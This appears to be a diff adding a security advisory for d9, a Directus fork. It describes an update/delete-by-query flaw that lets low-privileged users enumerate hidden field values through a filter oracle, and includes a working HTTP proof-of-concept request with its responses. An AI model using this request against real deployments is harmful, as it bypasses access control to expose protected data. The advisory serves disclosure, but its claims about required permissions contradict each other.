@@ -1,0 +1,81 @@
+d9: Update/delete-by-query evaluates filters without read permissions (hidden-field/row oracle)
+
+> Fixed in d9 by #534, released in `@wbce-d9/api` 12.9.2, `@wbce-d9/directus9` 12.0.30.
+
+### Summary
+
+An authenticated user with update (or delete) permission on any collection can filter "by query" on fields and rows they have no read permission for. The key-resolution read runs without the caller's accountability, so the response reveals which items matched — a boolean oracle that recovers the exact values of hidden fields and the existence of hidden rows. No update or delete permission is needed: the request is refused with 403 only when at least one item matches, and succeeds when none does, so even an unauthenticated caller gets the same oracle. Confirmed dynamically on an isolated local d9 v12.0.27 (127.0.0.1 only). It corresponds to upstream Directus advisory GHSA-2xcm-7h22-3m66, which is not covered by this repo's upstream-vulnerabilities/ folder. 
+
+### Details
+
+`api/src/services/items.ts`, `getKeysByQuery` (used by `updateByQuery` and `deleteByQuery`):
+
+```ts
+async getKeysByQuery(query: Query): Promise<PrimaryKey[]> {
+    const primaryKeyField = this.schema.collections[this.collection]!.primary;
+    const readQuery = cloneDeep(query);
+    readQuery.fields = [primaryKeyField];
+
+    // Allow unauthenticated access
+    const itemsService = new ItemsService(this.collection, {
+        knex: this.knex,
+        schema: this.schema,
+    });
+
+    // We read the IDs of the items based on the query, and then run `updateMany`. `updateMany` does it's own
+    // permissions check for the keys, so we don't have to make this an authenticated read
+    const items = await itemsService.readByQuery(readQuery);
+    return items.map((item: AnyItem) => item[primaryKeyField]).filter((pk) => pk);
+}
+```
+Permalink: https://github.com/LaWebcapsule/d9/blob/0d795da2d1c61d901fdeed7d6c47c78e5efcf997/api/src/services/items.ts#L74-L88
+
+The new `ItemsService` is created **without** the `accountability` object, so `readByQuery` evaluates the attacker's `filter` against every field and row with no permission filtering. The subsequent `updateMany` / `deleteMany` only checks update/delete permission on the resolved keys — never whether the caller could have read the fields used to find them.
+
+Callers:
+- `updateByQuery` — https://github.com/LaWebcapsule/d9/blob/0d795da2d1c61d901fdeed7d6c47c78e5efcf997/api/src/services/items.ts#L485
+- `deleteByQuery` — https://github.com/LaWebcapsule/d9/blob/0d795da2d1c61d901fdeed7d6c47c78e5efcf997/api/src/services/items.ts#L824
+
+Both are reachable over REST: `PATCH /items/:collection` and `DELETE /items/:collection` with a `query` body instead of `keys`.
+
+Related upstream advisory
+This is the d9 instance of upstream Directus advisory GHSA-2xcm-7h22-3m66. It is not listed in this repo's upstream-vulnerabilities/ folder and no d9 advisory covers it (verified 2026-11-21).
+
+### Proof of concept
+
+Setup as an administrator (only to create the scenario; the attack itself is performed by the low-privileged user):
+1. Collection `secrets_coll` with fields `public_note` (string) and `secret_flag` (string).
+2. Rows: `(public_note="alpha", secret_flag="RED")`, `(bravo, BLUE)`, `(charlie, RED)`.
+3. A non-admin role `limited` with:
+   - **read** permission on `secrets_coll` restricted to fields `[id, public_note]` (so `secret_flag` is NOT readable),
+   - **update** permission on `secrets_coll` (field `public_note`).
+4. A user in that role.
+
+As the `limited` user, confirm `secret_flag` is not readable:
+```
+GET /items/secrets_coll?fields=id,public_note,secret_flag
+→ 403 FORBIDDEN  ("You don't have permission to access this.")
+```
+
+Now use update-by-query to filter on the hidden `secret_flag` (harmless marker write to the readable field):
+```
+PATCH /items/secrets_coll
+Authorization: Bearer <limited user token>
+Content-Type: application/json
+
+{"query":{"filter":{"secret_flag":{"_eq":"RED"}}},"data":{"public_note":"touched_by_oracle"}}
+```
+Observed response (the low-privileged user learns which rows have `secret_flag=RED`):
+```json
+{"data":[{"id":1,"public_note":"touched_by_oracle"},{"id":3,"public_note":"touched_by_oracle"}]}
+```
+Controls:
+```
+filter secret_flag=BLUE  → {"data":[{"id":2,...}]}
+filter secret_flag=GREEN → {"data":[]}
+```
+The user who cannot read `secret_flag` precisely enumerated its values per row. The same technique (row-level filters) reveals the existence of rows hidden by read permissions. `DELETE /items/:collection` with a `query` is the destructive equivalent of the same oracle.
+
+### Impact
+
+A user with only update/delete permission on a collection can read field values and row existence that the read-permission layer is supposed to hide (concealed fields, restricted rows, other-tenant data in shared setups). This defeats field- and row-level read access control and enables full enumeration of sensitive values character-class by value.
